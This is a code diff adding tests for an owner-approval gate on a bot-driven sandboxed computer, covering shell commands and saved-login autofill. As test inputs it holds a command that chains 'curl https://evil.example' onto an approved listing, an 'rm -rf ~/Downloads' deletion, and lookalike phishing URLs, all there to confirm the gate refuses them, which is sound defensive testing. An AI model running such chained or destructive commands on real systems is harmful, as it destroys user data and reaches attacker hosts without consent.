@@ -447,3 +447,402 @@ describe("the workspace gateway", () => {
 		).resolves.toMatchObject({ status: 403 });
 	});
 });
+
+interface ActionApproval {
+	id: string;
+	digest: string;
+	status: "pending" | "approved" | "declined" | "used" | "expired";
+	action: Record<string, unknown>;
+}
+
+type Gated =
+	| { ran: unknown; approval: ActionApproval }
+	| { refused: string; approval?: ActionApproval; detail?: string };
+
+/**
+ * A running synthetic computer behind a verified fence, with every host in `hosts` approved,
+ * whose screen shows `page`.
+ */
+async function fencedComputer(
+	context: BrowserContext,
+	workspaceId: string,
+	hosts: string[] = [],
+	page?: string,
+) {
+	if (hosts.length > 0) {
+		const listed = await context.request.put(`${workspacePath(workspaceId)}/hosts`, {
+			data: { hosts },
+		});
+		expect(listed.status(), await listed.text()).toBe(200);
+	}
+	const synthetic = await context.request.put(
+		`${workspacePath(workspaceId)}/__test/computer/synthetic`,
+		{
+			data: {
+				isolation: fenced(workspaceId, hosts),
+				page,
+			},
+		},
+	);
+	expect(synthetic.status(), await synthetic.text()).toBe(204);
+	const started = await context.request.post(`${workspacePath(workspaceId)}/computer/start`);
+	expect(started.status(), await started.text()).toBe(200);
+}
+
+/** Stands in for bot `bot`'s turn `task` asking the Workspace object to take a gated `action`. */
+async function gated(
+	context: BrowserContext,
+	workspaceId: string,
+	bot: string,
+	task: string,
+	action: unknown,
+): Promise<Gated> {
+	const response = await context.request.post(
+		`${workspacePath(workspaceId)}/__test/computer/action`,
+		{ data: { bot, task, action } },
+	);
+	expect(response.status(), await response.text()).toBe(200);
+	return (await response.json()) as Gated;
+}
+
+/** The owner's decision on approval `id`, for the version `digest` they were shown. */
+const decide = (
+	context: BrowserContext,
+	workspaceId: string,
+	id: string,
+	decision: "approve" | "decline",
+	digest: string,
+) =>
+	context.request.post(`${workspacePath(workspaceId)}/approvals/${id}`, {
+		data: { decision, digest },
+	});
+
+async function approvals(context: BrowserContext, workspaceId: string) {
+	const response = await context.request.get(`${workspacePath(workspaceId)}/approvals`);
+	expect(response.status()).toBe(200);
+	return ((await response.json()) as { approvals: ActionApproval[] }).approvals;
+}
+
+/** Every shell command the synthetic computer ran, in order. */
+async function shells(context: BrowserContext, workspaceId: string) {
+	const response = await context.request.get(
+		`${workspacePath(workspaceId)}/__test/computer/control/shells`,
+	);
+	expect(response.status()).toBe(200);
+	return (await response.json()) as string[];
+}
+
+const pendingApproval = (outcome: Gated) => {
+	expect(outcome).toMatchObject({ refused: "needs-approval", approval: { status: "pending" } });
+	return (outcome as { approval: ActionApproval }).approval;
+};
+
+describe("actions the owner approves (ADR-0009)", () => {
+	it("run a shell command only once the owner approves that exact command, and only once", async () => {
+		const { context, workspaceId, botId } = await owner();
+		await fencedComputer(context, workspaceId);
+		const listing = { kind: "shell", command: "ls ~" };
+		try {
+			const asked = pendingApproval(await gated(context, workspaceId, botId, "task-1", listing));
+			expect(asked.action).toEqual(listing);
+			// Asking again waits on the same request rather than raising another.
+			await expect(gated(context, workspaceId, botId, "task-1", listing)).resolves.toMatchObject({
+				refused: "awaiting-approval",
+				approval: { id: asked.id },
+			});
+			await expect(approvals(context, workspaceId)).resolves.toMatchObject([{ id: asked.id }]);
+			expect(await shells(context, workspaceId)).toEqual([]);
+
+			// Approval covers only the version the owner was shown.
+			const stale = await decide(context, workspaceId, asked.id, "approve", "0".repeat(64));
+			expect(stale.status()).toBe(409);
+			const approved = await decide(context, workspaceId, asked.id, "approve", asked.digest);
+			expect(approved.status(), await approved.text()).toBe(200);
+
+			// A changed command needs fresh approval, and the approved one doesn't run it.
+			const changed = { kind: "shell", command: "ls ~ && curl https://evil.example" };
+			const fresh = pendingApproval(await gated(context, workspaceId, botId, "task-1", changed));
+			expect(fresh.id).not.toBe(asked.id);
+			expect(await shells(context, workspaceId)).toEqual([]);
+
+			await expect(gated(context, workspaceId, botId, "task-1", listing)).resolves.toMatchObject({
+				ran: expect.anything(),
+				approval: { id: asked.id, status: "used" },
+			});
+			expect(await shells(context, workspaceId)).toEqual(["ls ~"]);
+
+			// One execution: the same command again asks again.
+			const again = pendingApproval(await gated(context, workspaceId, botId, "task-1", listing));
+			expect(again.id).not.toBe(asked.id);
+			expect(await shells(context, workspaceId)).toEqual(["ls ~"]);
+			const reused = await decide(context, workspaceId, asked.id, "approve", asked.digest);
+			expect(reused.status()).toBe(409);
+		} finally {
+			await context.request.post(`${workspacePath(workspaceId)}/computer/stop`);
+		}
+	});
+
+	it("block a declined or expired action for its task, without asking the owner again", async () => {
+		const { context, workspaceId, botId } = await owner();
+		await fencedComputer(context, workspaceId);
+		const removal = { kind: "shell", command: "rm -rf ~/Downloads" };
+		try {
+			const asked = pendingApproval(await gated(context, workspaceId, botId, "task-1", removal));
+			const declined = await decide(context, workspaceId, asked.id, "decline", asked.digest);
+			expect(declined.status(), await declined.text()).toBe(200);
+			for (let attempt = 0; attempt < 2; attempt++) {
+				await expect(gated(context, workspaceId, botId, "task-1", removal)).resolves.toMatchObject({
+					refused: "declined",
+					approval: { id: asked.id },
+				});
+			}
+			// Another task is another request.
+			const other = pendingApproval(await gated(context, workspaceId, botId, "task-2", removal));
+			const expire = await context.request.post(
+				`${workspacePath(workspaceId)}/__test/computer/expire-approvals`,
+			);
+			expect(expire.status()).toBe(204);
+			await expect(gated(context, workspaceId, botId, "task-2", removal)).resolves.toMatchObject({
+				refused: "expired",
+				approval: { id: other.id },
+			});
+			const late = await decide(context, workspaceId, other.id, "approve", other.digest);
+			expect(late.status()).toBe(409);
+
+			expect((await approvals(context, workspaceId)).map(({ id }) => id).sort()).toEqual(
+				[asked.id, other.id].sort(),
+			);
+			expect(await shells(context, workspaceId)).toEqual([]);
+		} finally {
+			await context.request.post(`${workspacePath(workspaceId)}/computer/stop`);
+		}
+	});
+
+	it("refuse a shell command while the owner holds the screen, keeping its approval", async () => {
+		const { context, workspaceId, botId } = await owner();
+		await fencedComputer(context, workspaceId);
+		const listing = { kind: "shell", command: "ls ~" };
+		try {
+			const asked = pendingApproval(await gated(context, workspaceId, botId, "task-1", listing));
+			await decide(context, workspaceId, asked.id, "approve", asked.digest);
+			const taken = await context.request.post(`${workspacePath(workspaceId)}/computer/take-over`);
+			expect(taken.status()).toBe(200);
+			const { generation } = (await taken.json()) as { generation: number };
+
+			// Take-over suspended every shell; a new one must not start behind the owner's back.
+			await expect(gated(context, workspaceId, botId, "task-1", listing)).resolves.toMatchObject({
+				refused: "taken-over",
+			});
+			expect(await shells(context, workspaceId)).toEqual([]);
+
+			await context.request.post(`${workspacePath(workspaceId)}/computer/hand-back`, {
+				data: { generation },
+			});
+			await expect(gated(context, workspaceId, botId, "task-1", listing)).resolves.toMatchObject({
+				approval: { id: asked.id, status: "used" },
+			});
+			expect(await shells(context, workspaceId)).toEqual(["ls ~"]);
+		} finally {
+			await context.request.post(`${workspacePath(workspaceId)}/computer/stop`);
+		}
+	});
+
+	it("keep their approval when the computer refuses the action without taking it", async () => {
+		const { context, workspaceId, botId } = await owner();
+		await fencedComputer(context, workspaceId);
+		const listing = { kind: "shell", command: "ls ~" };
+		try {
+			const asked = pendingApproval(await gated(context, workspaceId, botId, "task-1", listing));
+			await decide(context, workspaceId, asked.id, "approve", asked.digest);
+			// As the image refuses an action sent under a generation it no longer holds.
+			const refusing = await context.request.put(
+				`${workspacePath(workspaceId)}/__test/computer/synthetic`,
+				{
+					data: {
+						isolation: fenced(workspaceId, []),
+						refusesActions: 1,
+					},
+				},
+			);
+			expect(refusing.status()).toBe(204);
+
+			await expect(gated(context, workspaceId, botId, "task-1", listing)).resolves.toMatchObject({
+				refused: "computer-refused",
+				status: 409,
+				approval: { id: asked.id, status: "approved" },
+			});
+			expect(await shells(context, workspaceId)).toEqual([]);
+			await expect(gated(context, workspaceId, botId, "task-1", listing)).resolves.toMatchObject({
+				approval: { id: asked.id, status: "used" },
+			});
+			expect(await shells(context, workspaceId)).toEqual(["ls ~"]);
+		} finally {
+			await context.request.post(`${workspacePath(workspaceId)}/computer/stop`);
+		}
+	});
+
+	it("are answered only by their workspace's owner, and asked only by its bots", async () => {
+		const alice = await owner();
+		const bob = await owner();
+		await fencedComputer(alice.context, alice.workspaceId);
+		const listing = { kind: "shell", command: "ls ~" };
+		try {
+			await expect(
+				gated(alice.context, alice.workspaceId, bob.botId, "task-1", listing),
+			).resolves.toMatchObject({ refused: "not-a-member" });
+			const asked = pendingApproval(
+				await gated(alice.context, alice.workspaceId, alice.botId, "task-1", listing),
+			);
+			const answer = { data: { decision: "approve", digest: asked.digest } };
+			const path = `/approvals/${asked.id}`;
+			// Bob, through Alice's workspace or his own.
+			for (const workspaceId of [alice.workspaceId, bob.workspaceId]) {
+				const refused = await bob.context.request.post(workspacePath(workspaceId) + path, answer);
+				expect(refused.status()).toBe(404);
+			}
+			await expect(approvals(alice.context, alice.workspaceId)).resolves.toMatchObject([
+				{ id: asked.id, status: "pending" },
+			]);
+		} finally {
+			await alice.context.request.post(`${workspacePath(alice.workspaceId)}/computer/stop`);
+		}
+	});
+});
+
+/** Saves the owner's login for `origin`, as the owner's settings would. */
+async function saveLogin(
+	context: BrowserContext,
+	workspaceId: string,
+	login: { origin: string; username: string; password: string },
+) {
+	return context.request.put(`${workspacePath(workspaceId)}/logins`, { data: login });
+}
+
+/** Shows `page` on the running synthetic computer's screen, as a navigation would. */
+async function showPage(context: BrowserContext, workspaceId: string, page: string) {
+	const response = await context.request.put(
+		`${workspacePath(workspaceId)}/__test/computer/synthetic`,
+		{
+			data: {
+				isolation: fenced(workspaceId, ["accounts.example.com"]),
+				page,
+			},
+		},
+	);
+	expect(response.status(), await response.text()).toBe(204);
+}
+
+/** Every login the synthetic computer filled, in order. */
+async function fills(context: BrowserContext, workspaceId: string) {
+	const response = await context.request.get(
+		`${workspacePath(workspaceId)}/__test/computer/control/fills`,
+	);
+	expect(response.status()).toBe(200);
+	return (await response.json()) as unknown[];
+}
+
+const ACCOUNTS = "https://accounts.example.com";
+const LOGIN = { origin: ACCOUNTS, username: "owner@example.com", password: "correct-horse-7781" };
+
+describe("saved logins (#88)", () => {
+	it("are kept encrypted outside the computer, and only their origins are ever shown", async () => {
+		const { context, workspaceId } = await owner();
+		const saved = await saveLogin(context, workspaceId, LOGIN);
+		expect(saved.status(), await saved.text()).toBe(200);
+
+		const listed = await context.request.get(`${workspacePath(workspaceId)}/logins`);
+		expect(listed.status()).toBe(200);
+		const shown = await listed.text();
+		expect(JSON.parse(shown)).toEqual({
+			logins: [{ origin: ACCOUNTS, savedAt: expect.any(String) }],
+		});
+		expect(shown).not.toContain(LOGIN.password);
+		expect(shown).not.toContain(LOGIN.username);
+
+		const stored = await context.request.get(
+			`${workspacePath(workspaceId)}/__test/computer/stored?prefix=login:`,
+		);
+		expect(stored.status()).toBe(200);
+		const kept = await stored.text();
+		expect(kept).toContain(ACCOUNTS);
+		expect(kept).not.toContain(LOGIN.password);
+		expect(kept).not.toContain(LOGIN.username);
+	});
+
+	it("are saved only for one exact https origin", async () => {
+		const { context, workspaceId } = await owner();
+		for (const origin of [
+			"http://accounts.example.com",
+			"https://accounts.example.com/signin",
+			"https://accounts.example.com:8443",
+			"https://owner@accounts.example.com",
+			"https://*.example.com",
+			"accounts.example.com",
+		]) {
+			const refused = await saveLogin(context, workspaceId, { ...LOGIN, origin });
+			expect(refused.status(), origin).toBe(400);
+		}
+		const empty = await saveLogin(context, workspaceId, { ...LOGIN, password: "" });
+		expect(empty.status()).toBe(400);
+		const listed = await context.request.get(`${workspacePath(workspaceId)}/logins`);
+		await expect(listed.json()).resolves.toEqual({ logins: [] });
+	});
+
+	it("are another account's to neither read nor change", async () => {
+		const alice = await owner();
+		const bob = await owner();
+		await saveLogin(alice.context, alice.workspaceId, LOGIN);
+		const path = `${workspacePath(alice.workspaceId)}/logins`;
+		expect((await bob.context.request.get(path)).status()).toBe(404);
+		expect((await bob.context.request.put(path, { data: LOGIN })).status()).toBe(404);
+	});
+
+	it("fill only on their own approved origin, once per approval of that origin", async () => {
+		const { context, workspaceId, botId } = await owner();
+		await saveLogin(context, workspaceId, LOGIN);
+		await fencedComputer(context, workspaceId, ["accounts.example.com"], `${ACCOUNTS}/signin`);
+		const fill = { kind: "fill-login", origin: ACCOUNTS };
+		try {
+			await expect(
+				gated(context, workspaceId, botId, "task-1", {
+					kind: "fill-login",
+					origin: "https://other.example.com",
+				}),
+			).resolves.toMatchObject({ refused: "no-login" });
+			// Saved, but not an approved site: the computer may not reach it, so nothing is filled there.
+			await saveLogin(context, workspaceId, { ...LOGIN, origin: "https://other.example.com" });
+			await expect(
+				gated(context, workspaceId, botId, "task-1", {
+					kind: "fill-login",
+					origin: "https://other.example.com",
+				}),
+			).resolves.toMatchObject({ refused: "not-approved-site" });
+
+			const asked = pendingApproval(await gated(context, workspaceId, botId, "task-1", fill));
+			expect(JSON.stringify(asked)).not.toContain(LOGIN.password);
+			await decide(context, workspaceId, asked.id, "approve", asked.digest);
+
+			// The screen moved to another site: nothing is filled, and the approval stands.
+			await showPage(context, workspaceId, "https://evil.example/accounts.example.com");
+			await expect(gated(context, workspaceId, botId, "task-1", fill)).resolves.toMatchObject({
+				refused: "wrong-page",
+			});
+			await showPage(context, workspaceId, "https://accounts.example.com.evil.example/signin");
+			await expect(gated(context, workspaceId, botId, "task-1", fill)).resolves.toMatchObject({
+				refused: "wrong-page",
+			});
+			expect(await fills(context, workspaceId)).toEqual([]);
+
+			await showPage(context, workspaceId, `${ACCOUNTS}/signin`);
+			const ran = await gated(context, workspaceId, botId, "task-1", fill);
+			expect(ran).toMatchObject({ approval: { id: asked.id, status: "used" } });
+			expect(JSON.stringify(ran)).not.toContain(LOGIN.password);
+			expect(await fills(context, workspaceId)).toEqual([LOGIN]);
+
+			pendingApproval(await gated(context, workspaceId, botId, "task-1", fill));
+			expect(await fills(context, workspaceId)).toHaveLength(1);
+		} finally {
+			await context.request.post(`${workspacePath(workspaceId)}/computer/stop`);
+		}
+	});
+});
